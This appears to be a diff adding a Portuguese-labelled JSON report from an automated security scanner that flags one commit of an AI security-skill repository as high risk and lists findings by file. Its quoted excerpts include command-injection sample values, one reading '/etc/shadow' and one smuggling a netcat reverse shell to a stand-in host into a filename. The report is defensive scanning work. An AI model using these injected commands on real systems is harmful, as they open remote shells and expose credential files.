@@ -1,0 +1,151 @@
+[
+ {
+  "commit": "5fed550c3f1e292fd823c03288eb121792e0a7fc",
+  "data": "2026-12-27",
+  "veredito": "VERMELHO",
+  "atalaia": "fb2a9a4",
+  "filtro": 4,
+  "trechos": [
+   [
+    "Envio de dado para fora",
+    "skills/antigravity/vbs-scan-security/rules/generic/15-cors-misconfig.md",
+    26,
+    "- Whitelist cố định nhiều domain bao gồm cả test domain (<U+0060>localhost<U+0060>, <U+0060>*.ngrok.io<U+0060> còn trong production)"
+   ],
+   [
+    "Lê segredo ou arquivo pessoal",
+    "skills/antigravity/vbs-scan-security/rules/generic/21-command-injection.md",
+    148,
+    "# file = \"x; cat /etc/shadow\""
+   ],
+   [
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skills/antigravity/vbs-scan-security/rules/languages/typescript/21-command-injection.md",
+    111,
+    "// File extension trick: filename = \"a.png; nc evil 4444 -e /bin/sh\""
+   ]
+  ],
+  "riscos": [
+   [
+    "alto",
+    "Abre acesso remoto ao computador (shell reverso)",
+    "skills/antigravity/vbs-scan-security/rules/languages/typescript/21-command-injection.md"
+   ],
+   [
+    "alto",
+    "Envio de dado para fora",
+    "skills/antigravity/vbs-scan-security/rules/generic/15-cors-misconfig.md"
+   ],
+   [
+    "alto",
+    "Fluxo tóxico: o mesmo arquivo lê segredo e fala com a internet",
+    "skills/antigravity/vbs-scan-security/rules/generic/21-command-injection.md"
+   ],
+   [
+    "alto",
+    "Lê segredo ou arquivo pessoal",
+    "skills/antigravity/vbs-scan-security/rules/generic/21-command-injection.md"
+   ],
+   [
+    "alto",
+    "Manda vazar ou revelar segredo",
+    "skills/antigravity/vbs-scan-security/rules/generic/10-path-traversal.md"
+   ],
+   [
+    "alto",
+    "Ordem escondida para a inteligência artificial",
+    "skills/antigravity/vbs-scan-security/rules/languages/dart/01-hardcoded-secret.md"
+   ],
+   [
+    "medio",
+    "Acessa a pasta pessoal ou o perfil do navegador",
+    "scripts/check-lessons.py"
+   ],
+   [
+    "medio",
+    "Apaga arquivo ou pasta",
+    "skills/antigravity/vbs-scan-security/SKILL.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (citado em documentação)",
+    "docs/en/installation.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (poder sensível)",
+    "skills/antigravity/vbs-scan-security/rules/generic/08-insecure-deserialization.md"
+   ],
+   [
+    "medio",
+    "Apaga ou destrói arquivo do sistema ou do usuário (só citado: padrão de busca)",
+    "skills/antigravity/vbs-scan-security/rules/languages/php/21-command-injection.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (citado em documentação)",
+    "docs/en/usage.md"
+   ],
+   [
+    "medio",
+    "Baixa da internet e executa na hora (poder sensível)",
+    "skills/antigravity/vbs-scan-security/references/sub-agent-prompts.md"
+   ],
+   [
+    "medio",
+    "Cita arquivo de usuários do sistema",
+    "skills/antigravity/vbs-scan-security/rules/generic/09-ssrf.md"
+   ],
+   [
+    "medio",
+    "Comando envia dado pela rede",
+    "skills/antigravity/vbs-scan-security/references/dependency-scan.md"
+   ],
+   [
+    "medio",
+    "Código embaralhado",
+    "skills/antigravity/vbs-scan-security/rules/generic/08-insecure-deserialization.md"
+   ],
+   [
+    "medio",
+    "Código envia dado pela rede",
+    "skills/antigravity/vbs-scan-security/rules/languages/python/09-ssrf.md"
+   ],
+   [
+    "medio",
+    "Executa comando ou código no computador",
+    "skills/antigravity/vbs-scan-security/references/data-flow-classification.md"
+   ],
+   [
+    "medio",
+    "Fala em extrair dado escondido (confira o contexto)",
+    "skills/antigravity/vbs-scan-security/rules/generic/22-vulnerable-dependency.md"
+   ],
+   [
+    "medio",
+    "Instala algo que continua rodando depois (poder sensível)",
+    "skills/antigravity/vbs-scan-security/rules/generic/10-path-traversal.md"
+   ],
+   [
+    "medio",
+    "Instrução sobre agir sem o usuário saber (confira o contexto)",
+    "tests/fixtures/saas-hard/mcp/src/index.ts"
+   ],
+   [
+    "medio",
+    "Lê segredo ou arquivo pessoal (poder sensível)",
+    "skills/antigravity/vbs-scan-security/rules/generic/05-slopsquatting.md"
+   ],
+   [
+    "medio",
+    "Monta consulta ao banco misturando o texto recebido (falha de segurança)",
+    "skills/antigravity/vbs-scan-security/references/data-flow-classification.md"
+   ],
+   [
+    "medio",
+    "Permissão ampla ou proteção desligada (poder sensível)",
+    "skills/antigravity/vbs-scan-security/rules/generic/14-jwt-none-algorithm.md"
+   ]
+  ]
+ }
+]
